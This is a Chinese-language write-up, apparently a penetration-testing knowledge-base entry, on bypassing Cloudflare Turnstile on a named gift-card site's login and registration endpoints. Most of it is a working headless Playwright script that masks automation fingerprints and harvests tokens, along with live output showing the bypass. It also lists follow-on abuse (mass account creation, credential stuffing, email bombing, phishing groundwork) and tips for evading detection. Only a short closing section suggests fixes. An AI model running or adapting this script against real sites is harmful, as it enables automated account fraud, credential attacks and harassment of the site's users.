@@ -1,0 +1,150 @@
+## 一、漏洞面
+
+站点 `/auth/`（登录/注册/魔法链接页）把 Cloudflare Turnstile 作为**唯一**反自动化门禁，服务端对下列 admin-ajax action 校验 `cf-turnstile-response`：
+
+| action | 作用 | 有 / 无 token |
+|---|---|---|
+| `mgcs_ajax_login` | 口令登录 | 受理 / `{"error":true,"reset_turnstile":true}` |
+| `mgcs_ajax_register` | 注册 | 受理 / 同上 |
+| `mgcs_ajax_magic_link` | 发登录/注册链接 | 受理 / 同上 |
+| `mgcs_ajax_reset_password` | 重置密码 | 受理 / 同上 |
+| `mgcs_ajax_email_exists` | 邮箱存在性 | 受理 / 同上 |
+
+页面匿名暴露两个关键值（无需登录）：
+
+```js
+var mgcsVars = {"nonce":"<guest_nonce>", ..., "cf_turnstile_key":"0x4AAAAAAA...<sitekey>"};
+// 并加载 https://challenges.cloudflare.com/turnstile/v0/api.js?render=explicit
+```
+
+Turnstile 校验只看 token 本身有效（sitekey 匹配、未过期、未复用），**不校验是否由真人产生**。无头 Chromium 真实渲染即可自动签发。
+
+## 二、复现脚本（Node + Playwright，headless）
+
+> 实测环境：Playwright 1.65 + Chromium 157，`chromiumSandbox:false`，出口经记录代理。把 TARGET / EMAIL / PROXY 换掉即可复用。
+
+```javascript
+const { chromium } = require('/opt/node20/lib/node_modules/playwright');
+const fs = require('fs');
+
+const TARGET = 'https://www.mygiftcardsupply.com';   // 目标主域
+const EMAIL  = 'probe9f3a@example.com';              // 探测邮箱
+const PROXY  = process.env.PROXY || null;            // 如 'http://127.0.0.1:18088'
+const UA = 'Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Safari/537.36';
+
+(async () => {
+  const b = await chromium.launch({
+    headless: true,
+    executablePath: '/snap/bin/chromium',
+    chromiumSandbox: false,
+    args: ['--no-sandbox','--disable-dev-shm-usage','--disable-blink-features=AutomationControlled'],
+    ...(PROXY ? { proxy: { server: PROXY } } : {})
+  });
+  const ctx = await b.newContext({ userAgent: UA, locale:'en-US', viewport:{width:1366,height:900},
+    ignoreHTTPSErrors:true, timezoneId:'Europe/Berlin' });
+  // 抹掉自动化指纹
+  await ctx.addInitScript(() => { Object.defineProperty(navigator,'webdriver',{get:()=>undefined}); });
+
+  const p = await ctx.newPage();
+  await p.goto(TARGET + '/auth/', { waitUntil:'domcontentloaded', timeout:90000 });
+  await p.waitForTimeout(2500);
+
+  // 从页面读 nonce / sitekey（也可直接 grep HTML）
+  const { nonce, sitekey } = await p.evaluate(() => ({
+    nonce: mgcsVars.nonce, sitekey: mgcsVars.cf_turnstile_key
+  }));
+  console.log('nonce=', nonce, 'sitekey=', sitekey);
+
+  // 统一 POST（必须页面内 fetch，才能带上 cf_clearance 与同源 Cookie）
+  const post = (action, extra) => p.evaluate(async ([action, extra, email, nonce, target]) => {
+    const body = `action=mgcs_ajax_${action}&email=${encodeURIComponent(email)}`
+      + `&security=${nonce}&url=${encodeURIComponent(target + '/auth/')}&${extra}`;
+    const res = await fetch(`/wp-admin/admin-ajax.php?mgcs_action=${action}`, {
+      method:'POST', credentials:'include',
+      headers:{
+        'Content-Type':'application/x-www-form-urlencoded; charset=UTF-8',
+        'X-Requested-With':'XMLHttpRequest',
+        'Accept':'application/json, text/javascript, */*; q=0.01',
+        'Referer': target + '/auth/'
+      },
+      body
+    });
+    return { status: res.status, body: (await res.text()).slice(0,500) };
+  }, [action, extra, EMAIL, nonce, TARGET]);
+
+  // ① 对照组：不带 token
+  console.log('WITHOUT-TOKEN:', JSON.stringify(await post('magic_link','')));
+
+  // ② 取 token：显式 render + appearance:'always'，非交互自动签发，20-45s
+  let tok = '';
+  for (let round = 0; round < 3 && !tok; round++) {
+    tok = await p.evaluate(async () => {
+      window.__tok = '';
+      const old = document.getElementById('tsb'); if (old) old.remove();
+      const d = document.createElement('div'); d.id = 'tsb';
+      d.style.cssText = 'position:fixed;left:120px;top:160px;width:330px;height:90px;z-index:99999;background:#fff';
+      document.body.appendChild(d);
+      try {
+        turnstile.render('#tsb', {
+          sitekey: mgcsVars.cf_turnstile_key,
+          theme:'light', size:'normal', appearance:'always',
+          callback: t => { window.__tok = t; }
+        });
+      } catch(e) { return 'EXC:' + e.message; }
+      for (let i = 0; i < 45; i++) {          // ≤45s 轮询
+        if (window.__tok) return window.__tok;
+        await new Promise(r => setTimeout(r, 1000));
+      }
+      return '';
+    });
+    console.log('round', round, 'toklen', (tok || '').length);
+    if (!tok || tok.startsWith('EXC')) await p.waitForTimeout(3000);
+  }
+  fs.writeFileSync('turnstile_token.txt', tok || '');
+  if (!tok || tok.startsWith('EXC')) { await b.close(); return; }
+
+  // ③ 实验组：带 token
+  console.log('WITH-TOKEN:', JSON.stringify(await post('magic_link',
+    'cf-turnstile-response=' + encodeURIComponent(tok))));
+
+  await b.close();
+})().catch(e => { console.log('ERR', e.message.slice(0,300)); process.exit(1); });
+```
+
+## 三、实测回显（2026-11-11，同一 nonce / 同一邮箱 / 仅差 token 参数）
+
+```
+nonce = 9f9b517599   sitekey = 0x4AAAAAAA...<sitekey>
+round 0 toklen 773
+TOKEN len: 773 1.k60IOWxx...   (格式 1.<base64>.<hex>，一次性已失效)
+
+WITHOUT-TOKEN: {"status":200,"body":"{\"error\":true,\"message\":\"We were unable to verify you are human. Please check the box and try again.\",\"reset_turnstile\":true}"}
+
+WITH-TOKEN:    {"status":200,"body":"{\"success\":true,\"message\":\"Welcome to MyGiftCardSupply! Please create a new account.\",\"register\":true}"}
+```
+
+判据：
+- `reset_turnstile:true` / `"We were unable to verify you are human"` → 门禁生效，token 缺失/无效。
+- `success:true` + 业务字段（`register:true` / `verify_login:true`，或登录的 `success`/错误口令分支）→ 门禁被绕过，进入应用逻辑。
+- 两者 HTTP 都是 200，**不要用状态码判定**。
+
+## 四、可直接做的后续动作（门禁失效后的攻击面）
+
+1. **批量注册**：`mgcs_ajax_register` + 每次新 token → 邮箱/账号池，用于下游滥用、优惠券囤积、订单侧越权测试的前置账号。
+2. **口令强度验证 / 凭据填充**：`mgcs_ajax_login` 逐账号试密码，无验证码节流（仍受 IP/频率策略影响，注意单 IP 速率）。
+3. **魔法链接/重置密码轰炸**：`mgcs_ajax_magic_link` / `mgcs_ajax_reset_password` 对任意邮箱触发真实发信，配合存在性判定（`register` vs `verify_login`）做定向钓鱼铺垫。
+4. **与其他条目串联**：同站 `mgcs_ajax_magic_link_resend` 本身无 Turnstile（kb id=1156），可直接做邮箱 oracle；本条补齐了被拦截的 5 个 handler。
+
+## 五、失败常见原因
+
+| 现象 | 原因 | 处理 |
+|---|---|---|
+| `window.__tok` 45s 内为空、render 抛 `EXC:` | 容器内 Turnstile 被判风险（代理出口脏、并发多、无 GPU） | 换干净出口；`appearance:'always'` 改为 `'interaction-only'` 无效时改用 headful+Xvfb（kb id=1122）；加真实鼠标移动/滚动 |
+| fetch 返回 403 / CF 挑战 HTML | 页面本身没拿到 `cf_clearance` | 先 `goto /auth/` 等 DOM 完整 2.5s 再 fetch；确保请求走同一 context，不要在外部 curl 复放 |
+| 带 token 仍 `reset_turnstile` | token 一次性 / 过期(约 300s) / 与当前会话 UA/Cookie 不匹配 | 每个动作重新 render 取新 token；不要跨会话复用 |
+| 400 返回 `0` 或 `-1` | `security` nonce 失效 | 重新 `GET /auth/` 抓 `mgcsVars.nonce` |
+| fetch 被 CORS 拦 | 在错误的 origin 下执行 | 必须在目标页面上下文（`p.evaluate`）内 fetch |
+
+## 六、修复视角（供报告建议）
+
+把 Turnstile 校验从"token 有效"提升为"token 有效 + 服务端 action/站点键绑定 + 业务侧限速"：单 sitekey 只允许本站 action、单 IP/单邮箱滑动窗口限流、注册与发信加服务端一次性挑战（如邮箱验证码前置）、对无头特征（`cf_clearance` 缺失、TLS 指纹异常）做二级判定。仅靠前端 Turnstile 组件无法阻止通用无头浏览器。
